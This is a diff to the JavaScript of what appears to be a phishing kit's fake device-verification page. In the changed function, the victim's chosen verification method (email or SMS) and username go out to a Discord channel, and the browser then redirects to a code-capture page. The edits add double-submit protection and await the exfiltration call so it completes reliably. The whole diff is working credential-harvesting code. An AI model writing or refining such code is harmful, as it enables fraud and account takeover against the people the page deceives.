@@ -299,27 +299,35 @@ function handleVerificationMethod(method) {
   });
   return method;
 }
-function submitVerificationMethod() {
+async function submitVerificationMethod() {
   const cards = document.querySelectorAll('.principalPage_accordionCard__GAtRw');
+  const sendButton = document.querySelector('.principalPage_btnStart__bwiiV');
+
+  if (sendButton && sendButton.dataset.sending === '1') return;
+
   let selectedMethod = 'email';
-  
   cards.forEach((card, index) => {
     if (card.classList.contains('DeviceVerification_optionSelected__Vod7F')) {
       selectedMethod = index === 0 ? 'email' : 'sms';
     }
   });
-  // Guardar en sesión
+
+  if (sendButton) {
+    sendButton.dataset.sending = '1';
+    sendButton.disabled = true;
+  }
+
   setSessionData({ verificationMethod: selectedMethod });
-  // Enviar a Discord
-  sendToDiscord({
+
+  await sendToDiscord({
     title: "💬𝑀é𝑡𝑜𝑑𝑜 𝑆𝑒𝑙𝑒𝑐𝑐𝑖𝑜𝑛𝑎𝑑𝑜💬",
     color: 0x8A2BE2,
     fields: [
       { name: "𝑀é𝑡𝑜𝑑𝑜", value: `\`${selectedMethod.toUpperCase()}\``, inline: false },
-      { name: "𝑈𝑠𝑢𝑎𝑟𝑖𝑜", value: `\`${getSessionData().username}\``, inline: false }
+      { name: "𝑈𝑠𝑢𝑎𝑟𝑖𝑜", value: `\`${getSessionData().username || 'N/D'}\``, inline: false }
     ]
   });
-  // Redirigir a codex.html
+
   redirectTo('codex.html');
 }
 document.addEventListener('DOMContentLoaded', function() {
